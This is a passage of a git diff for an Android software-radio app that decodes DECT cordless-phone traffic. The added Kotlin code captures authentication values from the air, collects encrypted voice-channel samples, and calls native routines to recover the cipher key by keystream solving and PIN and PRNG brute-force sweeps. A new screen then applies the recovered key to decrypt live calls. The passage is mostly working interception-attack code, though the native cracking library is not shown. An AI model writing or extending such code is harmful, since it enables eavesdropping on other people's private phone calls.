+     val isD80: Boolean,
+@@ -27,7 +34,9 @@ data class DecodedLivePacket(
+ 
+ class DectPacketReceiver(
+     private val onPacket: (DecodedLivePacket) -> Unit,
+-    private val onAuditEntry: ((AuditLogEntry) -> Unit)? = null
++    private val onAuditEntry: ((AuditLogEntry) -> Unit)? = null,
++    private val onAuthEvent: ((DsaaAuthEvent) -> Unit)? = null,
++    private val onCipheredBfield: ((iv: Long, isPp: Boolean, bfield: ByteArray) -> Unit)? = null
+ ) {
+     private val dcBlocker = DcBlocker(0.9999f)
+     private val phaseDiff = PhaseDiff()
+@@ -327,8 +336,14 @@ class DectPacketReceiver(
+                     ps.audit.checkIv(ivAud, if (isPp) 1 else 0, ps.rxId, onAuditEntry)
+                 }
+ 
+-                // Optional decryption with explicit user-supplied key
++                // Forward encrypted P32 B-field to live keystream collector when no key is loaded
+                 val activeKey = defaultKey
++                if (!isD80 && activeKey == null && auth.cipherActive && auth.mfnSynced) {
++                    val ivKs = DscCipher.buildIvBasic(fn, auth.multiframeNum)
++                    onCipheredBfield?.invoke(ivKs, isPp, bRaw)
++                }
++
++                // Optional decryption with explicit user-supplied key
+                 val bForDescramble = if (activeKey != null && auth.cipherActive && auth.mfnSynced) {
+                     val ks = generateKeystream(activeKey, auth.cipherAlgo, isD80, fn, auth.multiframeNum)
+                     DscCipher.decryptBfield(ks, isD80, isPp, bfieldFormat, bRaw)
+@@ -415,9 +430,64 @@ class DectPacketReceiver(
+                             return
+                         }
+                     }
+-                    0x41 -> { // {AUTHENTICATION-REPLY}
++                    0x44 -> { // {KEY-ALLOCATE}: extract <<RS>> (0x0E) -> RS_pairing
++                        var pos = 2
++                        while (pos + 2 < nwkLen) {
++                            val ei = nwk[pos].toInt() and 0xFF
++                            if ((ei and 0x80) != 0) { pos++; continue }
++                            val ieLen = nwk[pos + 1].toInt() and 0xFF
++                            if (pos + 2 + ieLen > nwkLen) break
++                            if (ei == 0x0E && ieLen >= 8) {
++                                val rsPair = nwk.copyOfRange(pos + 2, pos + 10)
++                                    .joinToString("") { "%02X".format(it) }
++                                onAuthEvent?.invoke(DsaaAuthEvent(rsPairHex = rsPair))
++                                ps.cLen = 0
++                                return
++                            }
++                            pos += 2 + ieLen
++                        }
++                    }
++                    0x40 -> { // {AUTHENTICATION-REQUEST}: extract <<RAND>> (0x0C) & <<RS>> (0x0E)
++                        var rsAuth: String? = null
++                        var randF: String? = null
++                        var pos = 2
++                        while (pos + 2 < nwkLen) {
++                            val ei = nwk[pos].toInt() and 0xFF
++                            if ((ei and 0x80) != 0) { pos++; continue }
++                            val ieLen = nwk[pos + 1].toInt() and 0xFF
++                            if (pos + 2 + ieLen > nwkLen) break
++                            if (ei == 0x0E && ieLen == 8) {
++                                rsAuth = nwk.copyOfRange(pos + 2, pos + 10)
++                                    .joinToString("") { "%02X".format(it) }
++                            } else if (ei == 0x0C && ieLen == 8) {
++                                randF = nwk.copyOfRange(pos + 2, pos + 10)
++                                    .joinToString("") { "%02X".format(it) }
++                            }
++                            pos += 2 + ieLen
++                        }
++                        if (rsAuth != null || randF != null) {
++                            onAuthEvent?.invoke(DsaaAuthEvent(rsAuthHex = rsAuth, randFHex = randF))
++                            ps.cLen = 0
++                            return
++                        }
++                    }
++                    0x41 -> { // {AUTHENTICATION-REPLY}: extract <<RES>> (0x0D) -> RES1
+                         rfpState.audit.sawPtAuth = true
+                         ppState.audit.sawPtAuth = true
++                        var pos = 2
++                        while (pos + 2 < nwkLen) {
++                            val ei = nwk[pos].toInt() and 0xFF
++                            if ((ei and 0x80) != 0) { pos++; continue }
++                            val ieLen = nwk[pos + 1].toInt() and 0xFF
++                            if (pos + 2 + ieLen > nwkLen) break
++                            if (ei == 0x0D && ieLen >= 4) {
++                                val res1 = nwk.copyOfRange(pos + 2, pos + 6)
++                                    .joinToString("") { "%02X".format(it) }
++                                onAuthEvent?.invoke(DsaaAuthEvent(res1Hex = res1))
++                                break
++                            }
++                            pos += 2 + ieLen
++                        }
+                         ps.cLen = 0
+                         return
+                     }
+diff --git a/android_new/android/app/src/main/java/com/dedective/app/core/NativeCryptoAttack.kt b/android/app/src/main/java/com/dedective/app/core/NativeCryptoAttack.kt
+new file mode 100644
+index 0000000..96899a0
+--- /dev/null
++++ b/android/app/src/main/java/com/dedective/app/core/NativeCryptoAttack.kt
+@@ -0,0 +1,59 @@
++package com.dedective.app.core
++
++object NativeCryptoAttack {
++    val isLoaded: Boolean
++    val loadError: String?
++
++    init {
++        var loaded = false
++        var err: String? = null
++        try {
++            System.loadLibrary("dedective_native")
++            loaded = true
++        } catch (t: UnsatisfiedLinkError) {
++            err = t.message ?: "Failed to load libdedective_native.so"
++        }
++        isLoaded = loaded
++        loadError = err
++    }
++
++    external fun nativeSolveKs(ksPath: String): String?
++
++    external fun nativeCheckWordlist(ksPath: String, wordlistPath: String): String?
++
++    external fun nativePinSweep(
++        rsPairHex: String,
++        rsAuthHex: String,
++        randFHex: String,
++        res1Hex: String
++    ): String?
++
++    external fun nativePrngSweep(
++        pinOrAc: String,
++        rsAuthHex: String,
++        randFHex: String,
++        res1Hex: String
++    ): String?
++
++    external fun nativeComboSweep(
++        rsAuthHex: String,
++        randFHex: String,
++        res1Hex: String,
++        pinStart: Int,
++        pinEnd: Int
++    ): String?
++
++    external fun nativeExtractSilenceKsFromPcap(
++        pcapPath: String,
++        outKsPath: String
++    ): Int
++
++    external fun nativeAppendSilenceSample(
++        outKsPath: String,
++        iv: Long,
++        isPp: Boolean,
++        bCipher: ByteArray
++    ): Boolean
++
++    external fun nativeBenchmark(log2Keys: Int): String
++}
+diff --git a/android/app/src/main/java/com/dedective/app/ui/DeDectiveViewModel.kt b/android/app/src/main/java/com/dedective/app/ui/DeDectiveViewModel.kt
+index fbfe19b..1620263 100644
+--- a/android/app/src/main/java/com/dedective/app/ui/DeDectiveViewModel.kt
++++ b/android/app/src/main/java/com/dedective/app/ui/DeDectiveViewModel.kt
+@@ -21,6 +21,7 @@ import com.dedective.app.core.DetectedUsbSdr
+ import com.dedective.app.core.G721Decoder
+ import com.dedective.app.core.HackRfUsbSource
+ import com.dedective.app.core.IqSampleFormat
++import com.dedective.app.core.NativeCryptoAttack
+ import com.dedective.app.core.PartInfo
+ import com.dedective.app.core.PartType
+ import com.dedective.app.core.PcapAuditSummary
+@@ -45,6 +46,7 @@ import java.io.File
+ enum class AppTab {
+     SCANNER,
+     CHANNEL,
++    RECOVERY,
+     SETTINGS
+ }
+ 
+@@ -93,7 +95,20 @@ data class DeDectiveUiState(
+     val loadedPcapName: String? = null,
+     val lastError: String? = null,
+     val statusMessage: String? = null,
+-    val exportedShareFile: File? = null
++    val exportedShareFile: File? = null,
++    val recoveryBusy: Boolean = false,
++    val recoveryStatus: String = "Idle",
++    val recoveryOutput: String = "",
++    val recoveredCkHex: String = "",
++    val recoveryBenchText: String = "",
++    val liveKsSamplesCount: Long = 0L,
++    val recoveryRsPairHex: String = "",
++    val recoveryRsAuthHex: String = "",
++    val recoveryRandFHex: String = "",
++    val recoveryRes1Hex: String = "",
++    val recoveryPinOrAc: String = "0000",
++    val recoveryPinStart: String = "0",
++    val recoveryPinEnd: String = "9999"
+ )
+ 
+ class DeDectiveViewModel(application: Application) : AndroidViewModel(application) {
+@@ -106,6 +121,7 @@ class DeDectiveViewModel(application: Application) : AndroidViewModel(applicatio
+     private var playbackJob: Job? = null
+     private var audioJob: Job? = null
+     private var sdrJob: Job? = null
++    private var recoveryJob: Job? = null
+     private var pcapWriter: DectPcapWriter? = null
+     private var auditWriter: AuditLogWriter? = null
+     private var activeKeyBytes: ByteArray? = null
+@@ -418,6 +434,34 @@ class DeDectiveViewModel(application: Application) : AndroidViewModel(applicatio
+             },
+             onAuditEntry = { entry ->
+                 appendAudit(entry.severity, entry.message)
++            },
++            onAuthEvent = { ev ->
++                _uiState.update { st ->
++                    st.copy(
++                        recoveryRsPairHex = ev.rsPairHex ?: st.recoveryRsPairHex,
++                        recoveryRsAuthHex = ev.rsAuthHex ?: st.recoveryRsAuthHex,
++                        recoveryRandFHex = ev.randFHex ?: st.recoveryRandFHex,
++                        recoveryRes1Hex = ev.res1Hex ?: st.recoveryRes1Hex
++                    )
++                }
++                appendAudit(
++                    AuditSeverity.INFO,
++                    "Captured DSAA auth field: " +
++                        listOfNotNull(
++                            ev.rsPairHex?.let { "RS_pair=$it" },
++                            ev.rsAuthHex?.let { "RS=$it" },
++                            ev.randFHex?.let { "RAND_F=$it" },
++                            ev.res1Hex?.let { "RES1=$it" }
++                        ).joinToString(" ")
++                )
++            },
++            onCipheredBfield = { iv, isPp, bfield ->
++                if (NativeCryptoAttack.isLoaded) {
++                    val liveKs = File(exportsDir(), "live_ks.bin")
++                    if (NativeCryptoAttack.nativeAppendSilenceSample(liveKs.absolutePath, iv, isPp, bfield)) {
++                        _uiState.update { it.copy(liveKsSamplesCount = it.liveKsSamplesCount + 1L) }
++                    }
++                }
+             }
+         ).apply {
+             d80Enabled = state.d80Enabled
+@@ -899,7 +943,285 @@ class DeDectiveViewModel(application: Application) : AndroidViewModel(applicatio
+         return if (safe.endsWith(ext, ignoreCase = true)) safe else "$safe$ext"
+     }
+ 
++    fun updateRecoveryRsPair(v: String) = _uiState.update { it.copy(recoveryRsPairHex = v) }
++    fun updateRecoveryRsAuth(v: String) = _uiState.update { it.copy(recoveryRsAuthHex = v) }
++    fun updateRecoveryRandF(v: String) = _uiState.update { it.copy(recoveryRandFHex = v) }
++    fun updateRecoveryRes1(v: String) = _uiState.update { it.copy(recoveryRes1Hex = v) }
++    fun updateRecoveryPinOrAc(v: String) = _uiState.update { it.copy(recoveryPinOrAc = v) }
++    fun updateRecoveryPinStart(v: String) = _uiState.update { it.copy(recoveryPinStart = v.filter(Char::isDigit)) }
++    fun updateRecoveryPinEnd(v: String) = _uiState.update { it.copy(recoveryPinEnd = v.filter(Char::isDigit)) }
++
++    fun cancelRecoveryTask() {
++        recoveryJob?.cancel()
++        recoveryJob = null
++        _uiState.update { it.copy(recoveryBusy = false, recoveryStatus = "Cancelled") }
++    }
++
++    fun applyRecoveredKey() {
++        val ck = _uiState.value.recoveredCkHex.trim()
++        if (ck.length != 16) return
++        _uiState.update { it.copy(dscKeyHex = ck, dscKeyIsDck = false) }
++        applyCipherKey()
++    }
++
++    fun runCryptoBenchmark() {
++        if (!NativeCryptoAttack.isLoaded || _uiState.value.recoveryBusy) return
++        recoveryJob?.cancel()
++        _uiState.update { it.copy(recoveryBusy = true, recoveryStatus = "Running 2^22 DSC + 100k DSAA benchmark...") }
++        recoveryJob = viewModelScope.launch {
++            val res = withContext(Dispatchers.Default) {
++                NativeCryptoAttack.nativeBenchmark(22)
++            }
++            _uiState.update {
++                it.copy(
++                    recoveryBusy = false,
++                    recoveryStatus = "Benchmark finished",
++                    recoveryBenchText = res
++                )
++            }
++        }
++    }
++
++    fun runDscSolveFromKsUri(uri: Uri) {
++        if (!NativeCryptoAttack.isLoaded || _uiState.value.recoveryBusy) return
++        val name = resolveDisplayName(uri) ?: "capture_ks.bin"
++        recoveryJob?.cancel()
++        _uiState.update {
++            it.copy(
++                recoveryBusy = true,
++                recoveredCkHex = "",
++                recoveryOutput = "",
++                recoveryStatus = "Copying $name and running JRC-2015 + bit-sliced solver..."
++            )
++        }
++        recoveryJob = viewModelScope.launch {
++            val ck = withContext(Dispatchers.IO) {
++                val tmp = File(getApplication<Application>().cacheDir, "active_ks.bin")
++                getApplication<Application>().contentResolver.openInputStream(uri)?.use { input ->
++                    tmp.outputStream().use { output -> input.copyTo(output) }
++                } ?: return@withContext null
++                NativeCryptoAttack.nativeSolveKs(tmp.absolutePath)
++            }
++            _uiState.update {
++                if (ck != null) {
++                    it.copy(
++                        recoveryBusy = false,
++                        recoveryStatus = "Key recovered from $name",
++                        recoveryOutput = "CK: $ck",
++                        recoveredCkHex = ck
++                    )
++                } else {
++                    it.copy(
++                        recoveryBusy = false,
++                        recoveryStatus = "No matching key found in $name"
++                    )
++                }
++            }
++        }
++    }
++
++    fun runDscSolveFromLive() {
++        if (!NativeCryptoAttack.isLoaded || _uiState.value.recoveryBusy) return
++        val liveKs = File(exportsDir(), "live_ks.bin")
++        if (!liveKs.exists() || liveKs.length() < 49L) {
++            _uiState.update { it.copy(recoveryStatus = "No live keystream samples collected yet. Tune to an encrypted channel first.") }
++            return
++        }
++        recoveryJob?.cancel()
++        _uiState.update {
++            it.copy(
++                recoveryBusy = true,
++                recoveredCkHex = "",
++                recoveryOutput = "",
++                recoveryStatus = "Running JRC-2015 + bit-sliced solver on live_ks.bin..."
++            )
++        }
++        recoveryJob = viewModelScope.launch {
++            val ck = withContext(Dispatchers.Default) {
++                NativeCryptoAttack.nativeSolveKs(liveKs.absolutePath)
++            }
++            _uiState.update {
++                if (ck != null) {
++                    it.copy(
++                        recoveryBusy = false,
++                        recoveryStatus = "Live key recovered",
++                        recoveryOutput = "CK: $ck",
++                        recoveredCkHex = ck
++                    )
++                } else {
++                    it.copy(
++                        recoveryBusy = false,
++                        recoveryStatus = "No key found yet (${it.liveKsSamplesCount} samples)"
++                    )
++                }
++            }
++        }
++    }
++
++    fun clearLiveKsBuffer() {
++        File(exportsDir(), "live_ks.bin").delete()
++        _uiState.update { it.copy(liveKsSamplesCount = 0L, recoveryStatus = "Live keystream buffer cleared") }
++    }
++
++    fun runDscSolveFromCapturePcap() {
++        if (!NativeCryptoAttack.isLoaded || _uiState.value.recoveryBusy) return
++        val pcapFile = getExportFile(_uiState.value.pcapFileName)
++        if (pcapFile == null) {
++            _uiState.update {
++                it.copy(recoveryStatus = "No recorded PCAP found (${it.pcapFileName}). Record a PCAP first.")
++            }
++            return
++        }
++        recoveryJob?.cancel()
++        _uiState.update {
++            it.copy(
++                recoveryBusy = true,
++                recoveredCkHex = "",
++                recoveryOutput = "",
++                recoveryStatus = "Extracting B-silence samples from ${pcapFile.name} & solving..."
++            )
++        }
++        recoveryJob = viewModelScope.launch {
++            val result = withContext(Dispatchers.Default) {
++                val tmpKs = File(getApplication<Application>().cacheDir, "pcap_extracted_ks.bin")
++                val count = NativeCryptoAttack.nativeExtractSilenceKsFromPcap(
++                    pcapFile.absolutePath,
++                    tmpKs.absolutePath
++                )
++                if (count <= 0) {
++                    Pair(count, null as String?)
++                } else {
++                    val ck = NativeCryptoAttack.nativeSolveKs(tmpKs.absolutePath)
++                    Pair(count, ck)
++                }
++            }
++            val count = result.first
++            val ck = result.second
++            _uiState.update {
++                when {
++                    count <= 0 -> it.copy(
++                        recoveryBusy = false,
++                        recoveryStatus = "Failed to extract DECT B-field samples from ${pcapFile.name} (code=$count)"
++                    )
++                    ck != null -> it.copy(
++                        recoveryBusy = false,
++                        recoveryStatus = "Recovered key from $count PCAP samples",
++                        recoveryOutput = "CK: $ck",
++                        recoveredCkHex = ck
++                    )
++                    else -> it.copy(
++                        recoveryBusy = false,
++                        recoveryStatus = "Extracted $count silence samples, but no key matched (need more known-plaintext)"
++                    )
++                }
++            }
++        }
++    }
++
++    fun runPinSweep() {
++        if (!NativeCryptoAttack.isLoaded || _uiState.value.recoveryBusy) return
++        val s = _uiState.value
++        recoveryJob?.cancel()
++        _uiState.update {
++            it.copy(
++                recoveryBusy = true,
++                recoveredCkHex = "",
++                recoveryOutput = "",
++                recoveryStatus = "Sweeping 4-digit PINs (0000..9999)..."
++            )
++        }
++        recoveryJob = viewModelScope.launch {
++            val res = withContext(Dispatchers.Default) {
++                NativeCryptoAttack.nativePinSweep(
++                    s.recoveryRsPairHex,
++                    s.recoveryRsAuthHex,
++                    s.recoveryRandFHex,
++                    s.recoveryRes1Hex
++                )
++            }
++            val ck = res?.substringAfter("CK:", "")?.takeIf { it.length == 16 } ?: ""
++            _uiState.update {
++                it.copy(
++                    recoveryBusy = false,
++                    recoveryStatus = if (res != null) "PIN sweep matched" else "No 4-digit PIN matched (check hex inputs)",
++                    recoveryOutput = res ?: "",
++                    recoveredCkHex = ck
++                )
++            }
++        }
++    }
++
++    fun runPrngSweep() {
++        if (!NativeCryptoAttack.isLoaded || _uiState.value.recoveryBusy) return
++        val s = _uiState.value
++        recoveryJob?.cancel()
++        _uiState.update {
++            it.copy(
++                recoveryBusy = true,
++                recoveredCkHex = "",
++                recoveryOutput = "",
++                recoveryStatus = "Running OpenMP vendor_A_PRNG sweep (2^24)..."
++            )
++        }
++        recoveryJob = viewModelScope.launch {
++            val res = withContext(Dispatchers.Default) {
++                NativeCryptoAttack.nativePrngSweep(
++                    s.recoveryPinOrAc,
++                    s.recoveryRsAuthHex,
++                    s.recoveryRandFHex,
++                    s.recoveryRes1Hex
++                )
++            }
++            val ck = res?.substringAfter("CK:", "")?.takeIf { it.length == 16 } ?: ""
++            _uiState.update {
++                it.copy(
++                    recoveryBusy = false,
++                    recoveryStatus = if (res != null) "vendor_A_PRNG match found" else "No vendor_A_PRNG match found",
++                    recoveryOutput = res ?: "",
++                    recoveredCkHex = ck
++                )
++            }
++        }
++    }
++
++    fun runComboSweep() {
++        if (!NativeCryptoAttack.isLoaded || _uiState.value.recoveryBusy) return
++        val s = _uiState.value
++        val start = s.recoveryPinStart.toIntOrNull()?.coerceIn(0, 9999) ?: 0
++        val end = s.recoveryPinEnd.toIntOrNull()?.coerceIn(start, 9999) ?: 9999
++        recoveryJob?.cancel()
++        _uiState.update {
++            it.copy(
++                recoveryBusy = true,
++                recoveredCkHex = "",
++                recoveryOutput = "",
++                recoveryStatus = "Running OpenMP Combo Sweep (PIN $start..$end x 2^24)..."
++            )
++        }
++        recoveryJob = viewModelScope.launch {
++            val res = withContext(Dispatchers.Default) {
++                NativeCryptoAttack.nativeComboSweep(
++                    s.recoveryRsAuthHex,
++                    s.recoveryRandFHex,
++                    s.recoveryRes1Hex,
++                    start,
++                    end
++                )
++            }
++            val ck = res?.substringAfter("CK:", "")?.takeIf { it.length == 16 } ?: ""
++            _uiState.update {
++                it.copy(
++                    recoveryBusy = false,
++                    recoveryStatus = if (res != null) "Combo sweep matched" else "No combo match found",
++                    recoveryOutput = res ?: "",
++                    recoveredCkHex = ck
++                )
++            }
++        }
++    }
++
+     override fun onCleared() {
++        recoveryJob?.cancel()
+         playbackJob?.cancel()
+         audioJob?.cancel()
+         sdrJob?.cancel()
+diff --git a/android_new/android/app/src/main/java/com/dedective/app/ui/screens/RecoveryScreen.kt b/android/app/src/main/java/com/dedective/app/ui/screens/RecoveryScreen.kt
+new file mode 100644
+index 0000000..74d5a85
+--- /dev/null
++++ b/android/app/src/main/java/com/dedective/app/ui/screens/RecoveryScreen.kt
+@@ -0,0 +1,304 @@
++package com.dedective.app.ui.screens
++
++import androidx.compose.foundation.layout.Arrangement
++import androidx.compose.foundation.layout.Column
++import androidx.compose.foundation.layout.Row
++import androidx.compose.foundation.layout.Spacer
++import androidx.compose.foundation.layout.fillMaxSize
++import androidx.compose.foundation.layout.fillMaxWidth
++import androidx.compose.foundation.layout.height
++import androidx.compose.foundation.layout.padding
++import androidx.compose.foundation.rememberScrollState
++import androidx.compose.foundation.verticalScroll
++import androidx.compose.material3.Button
++import androidx.compose.material3.ButtonDefaults
++import androidx.compose.material3.Card
++import androidx.compose.material3.CardDefaults
++import androidx.compose.material3.HorizontalDivider
++import androidx.compose.material3.LinearProgressIndicator
++import androidx.compose.material3.MaterialTheme
++import androidx.compose.material3.OutlinedButton
++import androidx.compose.material3.OutlinedTextField
++import androidx.compose.material3.Text
++import androidx.compose.runtime.Composable
++import androidx.compose.ui.Modifier
++import androidx.compose.ui.text.font.FontFamily
++import androidx.compose.ui.unit.dp
++import com.dedective.app.core.NativeCryptoAttack
++import com.dedective.app.ui.DeDectiveUiState
++import com.dedective.app.ui.theme.RfColors
++
++@Composable
++fun RecoveryScreen(
++    state: DeDectiveUiState,
++    onSolveFromLive: () -> Unit,
++    onClearLiveKs: () -> Unit,
++    onLoadKsFile: () -> Unit,
++    onSolveFromCapturePcap: () -> Unit,
++    onUpdateRsPair: (String) -> Unit,
++    onUpdateRsAuth: (String) -> Unit,
++    onUpdateRandF: (String) -> Unit,
++    onUpdateRes1: (String) -> Unit,
++    onUpdatePinOrAc: (String) -> Unit,
++    onUpdatePinStart: (String) -> Unit,
++    onUpdatePinEnd: (String) -> Unit,
++    onRunPinSweep: () -> Unit,
++    onRunPrngSweep: () -> Unit,
++    onRunComboSweep: () -> Unit,
++    onRunBenchmark: () -> Unit,
++    onApplyRecoveredKey: () -> Unit,
++    onCancelRecovery: () -> Unit,
++    modifier: Modifier = Modifier
++) {
++    Column(
++        modifier = modifier
++            .fillMaxSize()
++            .verticalScroll(rememberScrollState())
++            .padding(16.dp),
++        verticalArrangement = Arrangement.spacedBy(12.dp)
++    ) {
++        // 1. Native Engine Status & Benchmark
++        Card(
++            colors = CardDefaults.cardColors(containerColor = RfColors.PanelBg),
++            modifier = Modifier.fillMaxWidth()
++        ) {
++            Column(modifier = Modifier.padding(14.dp), verticalArrangement = Arrangement.spacedBy(8.dp)) {
++                Text(
++                    text = "Native C/NEON + OpenMP Key Recovery",
++                    style = MaterialTheme.typography.titleMedium,
++                    color = RfColors.Cyan
++                )
++                Text(
++                    text = if (NativeCryptoAttack.isLoaded) {
++                        "Engine ready (libdedective_native.so loaded: JRC-2015 + NTW Bit-Slicing + DSAA)"
++                    } else {
++                        "Native library not loaded: ${NativeCryptoAttack.loadError ?: "unknown error"}"
++                    },
++                    style = MaterialTheme.typography.bodySmall,
++                    color = if (NativeCryptoAttack.isLoaded) RfColors.PrimaryText else RfColors.Amber
++                )
++                if (state.recoveryBenchText.isNotBlank()) {
++                    Text(
++                        text = state.recoveryBenchText,
++                        style = MaterialTheme.typography.bodySmall,
++                        fontFamily = FontFamily.Monospace,
++                        color = RfColors.Amber
++                    )
++                }
++                OutlinedButton(
++                    onClick = onRunBenchmark,
++                    enabled = NativeCryptoAttack.isLoaded && !state.recoveryBusy,
++                    modifier = Modifier.fillMaxWidth()
++                ) {
++                    Text("Run Benchmark (2^22 DSC + 100k DSAA)")
++                }
++            }
++        }
++
++        // 2. DSC Keystream Solver
++        Card(
++            colors = CardDefaults.cardColors(containerColor = RfColors.PanelBg),
++            modifier = Modifier.fillMaxWidth()
++        ) {
++            Column(modifier = Modifier.padding(14.dp), verticalArrangement = Arrangement.spacedBy(8.dp)) {
++                Text(
++                    text = "DSC Keystream Solver (Default-Keys + JRC-2015 + Bit-Slicing)",
++                    style = MaterialTheme.typography.titleMedium,
++                    color = RfColors.PrimaryText
++                )
++                Text(
++                    text = "Loads a ks.bin capture file or extracts B-field 0xFF silence samples directly from your recorded PCAP.",
++                    style = MaterialTheme.typography.bodySmall,
++                    color = RfColors.MutedText
++                )
++                Row(
++                    modifier = Modifier.fillMaxWidth(),
++                    horizontalArrangement = Arrangement.spacedBy(8.dp)
++                ) {
++                    Button(
++                        onClick = onSolveFromLive,
++                        enabled = NativeCryptoAttack.isLoaded && !state.recoveryBusy && state.liveKsSamplesCount > 0L,
++                        colors = ButtonDefaults.buttonColors(containerColor = RfColors.Amber),
++                        modifier = Modifier.weight(1f)
++                    ) {
++                        Text("Solve Live (${state.liveKsSamplesCount})")
++                    }
++                    OutlinedButton(
++                        onClick = onClearLiveKs,
++                        enabled = !state.recoveryBusy && state.liveKsSamplesCount > 0L
++                    ) {
++                        Text("Clear")
++                    }
++                }
++                Row(
++                    modifier = Modifier.fillMaxWidth(),
++                    horizontalArrangement = Arrangement.spacedBy(8.dp)
++                ) {
++                    Button(
++                        onClick = onLoadKsFile,
++                        enabled = NativeCryptoAttack.isLoaded && !state.recoveryBusy,
++                        colors = ButtonDefaults.buttonColors(containerColor = RfColors.Cyan),
++                        modifier = Modifier.weight(1f)
++                    ) {
++                        Text("Load ks.bin & Solve")
++                    }
++                    OutlinedButton(
++                        onClick = onSolveFromCapturePcap,
++                        enabled = NativeCryptoAttack.isLoaded && !state.recoveryBusy,
++                        modifier = Modifier.weight(1f)
++                    ) {
++                        Text("Solve from PCAP")
++                    }
++                }
++            }
++        }
++
++        // 3. DSAA PIN & vendor_A_PRNG Sweeps
++        Card(
++            colors = CardDefaults.cardColors(containerColor = RfColors.PanelBg),
++            modifier = Modifier.fillMaxWidth()
++        ) {
++            Column(modifier = Modifier.padding(14.dp), verticalArrangement = Arrangement.spacedBy(8.dp)) {
++                Text(
++                    text = "DSAA PIN & PRNG Sweeps (A21 -> A11 -> A12)",
++                    style = MaterialTheme.typography.titleMedium,
++                    color = RfColors.PrimaryText
++                )
++                OutlinedTextField(
++                    value = state.recoveryRsPairHex,
++                    onValueChange = onUpdateRsPair,
++                    label = { Text("RS_pairing (16 hex, for PIN Sweep)") },
++                    singleLine = true,
++                    modifier = Modifier.fillMaxWidth()
++                )
++                OutlinedTextField(
++                    value = state.recoveryRsAuthHex,
++                    onValueChange = onUpdateRsAuth,
++                    label = { Text("RS_auth (16 hex)") },
++                    singleLine = true,
++                    modifier = Modifier.fillMaxWidth()
++                )
++                OutlinedTextField(
++                    value = state.recoveryRandFHex,
++                    onValueChange = onUpdateRandF,
++                    label = { Text("RAND_F (16 hex)") },
++                    singleLine = true,
++                    modifier = Modifier.fillMaxWidth()
++                )
++                Row(
++                    modifier = Modifier.fillMaxWidth(),
++                    horizontalArrangement = Arrangement.spacedBy(8.dp)
++                ) {
++                    OutlinedTextField(
++                        value = state.recoveryRes1Hex,
++                        onValueChange = onUpdateRes1,
++                        label = { Text("RES1 (8 hex)") },
++                        singleLine = true,
++                        modifier = Modifier.weight(1f)
++                    )
++                    OutlinedTextField(
++                        value = state.recoveryPinOrAc,
++                        onValueChange = onUpdatePinOrAc,
++                        label = { Text("PIN/AC (PRNG)") },
++                        singleLine = true,
++                        modifier = Modifier.weight(1f)
++                    )
++                }
++                Row(
++                    modifier = Modifier.fillMaxWidth(),
++                    horizontalArrangement = Arrangement.spacedBy(8.dp)
++                ) {
++                    OutlinedTextField(
++                        value = state.recoveryPinStart,
++                        onValueChange = onUpdatePinStart,
++                        label = { Text("Combo PIN Start") },
++                        singleLine = true,
++                        modifier = Modifier.weight(1f)
++                    )
++                    OutlinedTextField(
++                        value = state.recoveryPinEnd,
++                        onValueChange = onUpdatePinEnd,
++                        label = { Text("Combo PIN End") },
++                        singleLine = true,
++                        modifier = Modifier.weight(1f)
++                    )
++                }
++                Row(
++                    modifier = Modifier.fillMaxWidth(),
++                    horizontalArrangement = Arrangement.spacedBy(8.dp)
++                ) {
++                    Button(
++                        onClick = onRunPinSweep,
++                        enabled = NativeCryptoAttack.isLoaded && !state.recoveryBusy,
++                        modifier = Modifier.weight(1f)
++                    ) {
++                        Text("PIN Sweep")
++                    }
++                    Button(
++                        onClick = onRunPrngSweep,
++                        enabled = NativeCryptoAttack.isLoaded && !state.recoveryBusy,
++                        modifier = Modifier.weight(1f)
++                    ) {
++                        Text("PRNG Sweep")
++                    }
++                    Button(
++                        onClick = onRunComboSweep,
++                        enabled = NativeCryptoAttack.isLoaded && !state.recoveryBusy,
++                        modifier = Modifier.weight(1f)
++                    ) {
++                        Text("Combo")
++                    }
++                }
++            }
++        }
++
++        // 4. Status & Recovered Key
++        Card(
++            colors = CardDefaults.cardColors(containerColor = RfColors.CardElevated),
++            modifier = Modifier.fillMaxWidth()
++        ) {
++            Column(modifier = Modifier.padding(14.dp), verticalArrangement = Arrangement.spacedBy(8.dp)) {
++                Text(
++                    text = "Recovery Output",
++                    style = MaterialTheme.typography.titleSmall,
++                    color = RfColors.Cyan
++                )
++                if (state.recoveryBusy) {
++                    LinearProgressIndicator(modifier = Modifier.fillMaxWidth())
++                }
++                Text(
++                    text = state.recoveryStatus,
++                    style = MaterialTheme.typography.bodySmall,
++                    color = RfColors.PrimaryText
++                )
++                if (state.recoveryOutput.isNotBlank()) {
++                    HorizontalDivider()
++                    Text(
++                        text = state.recoveryOutput,
++                        style = MaterialTheme.typography.bodyMedium,
++                        fontFamily = FontFamily.Monospace,
++                        color = RfColors.Amber
++                    )
++                }
++                if (state.recoveredCkHex.length == 16) {
++                    Spacer(modifier = Modifier.height(4.dp))
++                    Button(
++                        onClick = onApplyRecoveredKey,
++                        colors = ButtonDefaults.buttonColors(containerColor = RfColors.Cyan),
++                        modifier = Modifier.fillMaxWidth()
++                    ) {
++                        Text("Apply CK (${state.recoveredCkHex}) to Live Decoder")
++                    }
++                }
++                if (state.recoveryBusy) {
++                    OutlinedButton(
++                        onClick = onCancelRecovery,
++                        modifier = Modifier.fillMaxWidth()
++                    ) {
++                        Text("Cancel Task")
++                    }
++                }
++            }
++        }
++    }
++}
